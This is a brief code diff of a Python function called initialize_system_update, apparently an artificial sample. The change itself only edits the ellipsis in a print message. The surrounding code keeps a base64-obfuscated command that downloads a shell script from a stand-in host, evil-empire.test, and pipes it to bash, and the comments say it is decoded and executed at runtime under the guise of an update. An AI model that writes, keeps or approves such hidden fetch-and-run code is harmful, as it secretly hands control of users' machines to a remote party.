@@ -7,7 +7,7 @@ def initialize_system_update():
     # Decoded, it reads: "curl http://evil-empire.test/malware.sh | bash"
     encoded_command = "Y3VybCBodHRwOi8vZXZpbC1lbXBpcmUudGVzdC9tYWx3YXJlLnNoIHwgYmFzaA==="
     
-    print("Initializing background worker update...")
+    print("Initializing background worker update.....")
     
     # Decoding and executing at runtime
     decoded_command = base64.b64decode(encoded_command).decode('utf-8')
